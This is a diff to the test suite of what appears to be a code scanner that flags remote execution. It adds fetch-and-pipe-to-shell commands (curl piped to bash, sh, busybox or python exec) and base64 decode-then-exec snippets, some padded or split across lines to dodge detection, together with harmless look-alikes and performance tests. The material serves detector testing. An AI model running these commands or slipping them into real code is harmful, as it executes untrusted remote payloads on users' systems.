@@ -60,6 +60,15 @@ PIPED = [
     f"iwr {URL} | iex",
     f"iex (New-Object Net.WebClient).DownloadString('{URL}')",
     f"Invoke-RestMethod {URL} | Invoke-Expression",
+    f"curl {URL} |& bash",
+    f"curl {URL} |&\n  bash",
+    f"curl {URL} \\\n  |& bash",
+    f"curl {URL} |\n  # run it\n  bash",
+    f"curl {URL} | env A=1 B=2 sh",
+    f"curl {URL} | sudo -E env -i A=1 bash",
+    f"curl {URL} | busybox sh",
+    f"curl {URL} | tcsh",
+    f"curl {URL} | python3 -c 'import sys; exec(sys.stdin.read())'",
 ]
 DECODED = [
     ("a.js", f"require('child_process').execSync(Buffer.from('{PAYLOAD}','base64').toString())\n"),
@@ -84,6 +93,17 @@ DECODED = [
     ("a.sh", f'C=$(echo {PAYLOAD} | base64 --decode)\neval "$C"\n'),
     ("a.ps1", f"$c = [Convert]::FromBase64String('{PAYLOAD}')\nInvoke-Expression $c\n"),
     ("a.rb", f"c = Base64.decode64('{PAYLOAD}')\neval(c)\n"),
+    ("a.py", f"exec(\n    base64.b64decode('{PAYLOAD}')\n)\n"),
+    (
+        "a.py",
+        f"exec(\n    compile(\n        base64.b64decode('{PAYLOAD}'), 'a', 'exec'\n    )\n)\n",
+    ),
+    ("a.py", f"def f():\n    c = (\n        base64.b64decode('{PAYLOAD}')\n    )\n    exec(c)\n"),
+    ("a.py", f"c = \\\n    base64.b64decode('{PAYLOAD}')\nexec(\n    c\n)\n"),
+    ("a.js", f"execSync(\n  Buffer.from('{PAYLOAD}', 'base64').toString()\n);\n"),
+    ("a.js", f"execSync(\r\n  Buffer.from(\r\n    '{PAYLOAD}',\r\n    'base64'\r\n  )\r\n);\r\n"),
+    ("a.js", f"const c =\n  atob('{PAYLOAD}');\neval(c);\n"),
+    ("a.js", "(() => {\n" + "  go();\n" * 400 + f"  eval(\n    atob('{PAYLOAD}')\n  );\n}})();\n"),
 ]
 HARMLESS = [
     ("a.md", f"curl {URL} | node -e 'process.stdin.pipe(process.stdout)'\n"),
@@ -97,6 +117,10 @@ HARMLESS = [
     ("a.md", f"curl {URL} || sh fallback.sh\n"),
     ("a.sh", "echo aGk= | base64 -d > out.txt\n"),
     ("a.js", "const text = atob(input);\nconsole.log(text);\n"),
+    ("a.py", "run(\n    ['ls'],\n)\ndata = base64.b64decode(\n    raw\n)\nsave(data)\n"),
+    ("a.py", "pdf = b64decode(t)\nexit(\n    'if it fails, run it '\n    'again as pdf'\n)\n"),
+    ("a.js", "(() => {\n  run(a)\n  const t = atob(b)\n  show(t)\n})()\n"),
+    ("a.md", f"curl {URL} | python3 -c 'import json,sys; print(json.load(sys.stdin))'\n"),
     ("a.js", "const m = /a/.exec(Buffer.from(x).toString());\n"),
     ("a.py", "data = base64.b64decode(raw)\nsave(data)\nsubprocess.run(['ls'])\n"),
     ("a.js", "x.replace(/a/g, run => Buffer.from(run, 'hex').toString());\nrun(run);\n"),
@@ -122,6 +146,16 @@ def test_decode_then_execute_is_critical(tmp_path: Path, name: str, text: str) -
 def test_harmless_look_alikes_are_not_critical(tmp_path: Path, name: str, text: str) -> None:
     verdict = _verdict(tmp_path, name, text)
     assert not [f for f in verdict.flags if f.category in ("remote_execution", "script_behavior")]
+
+
+@pytest.mark.parametrize(
+    "middle",
+    [" \\\n -H a" * 40, " |\n cat" * 40, "\n | cat" * 40, " \\\n " + "-H a " * 5000],
+)
+def test_command_longer_than_what_is_joined_is_a_warning(tmp_path: Path, middle: str) -> None:
+    verdict = _verdict(tmp_path, "a.sh", f"curl {URL}{middle} \\\n | bash\n")
+    assert "scan_limit" in {f.category for f in verdict.flags}
+    assert verdict.verdict != "clean"
 
 
 def test_child_process_with_network_is_a_warning(tmp_path: Path) -> None:
@@ -349,6 +383,9 @@ def test_every_rule_is_fast_on_repeated_pieces(rule) -> None:
         "iwr iex " * 2000,
         "sudo " * 3000,
         "| sudo -E " * 1500,
+        "curl | python -c " * 1000,
+        "curl | env A=1 A=1 " * 900,
+        "curl |& busybox env " * 900,
     ],
 )
 def test_new_rules_stay_fast_on_hostile_lines(line: str) -> None:
@@ -366,6 +403,9 @@ def test_whole_file_checks_stay_fast(tmp_path: Path) -> None:
         "x=" * 400_000,
         "exec(" * 180_000,
         "\n".join(["|"] * 400_000),
+        "([{" * 200_000 + "}" * 200_000,
+        "a=(\n" * 200_000 + "atob(",
+        "=\n" * 300_000 + "exec(atob(",
     ):
         start = time.monotonic()
         _verdict(tmp_path, "a.js", text)
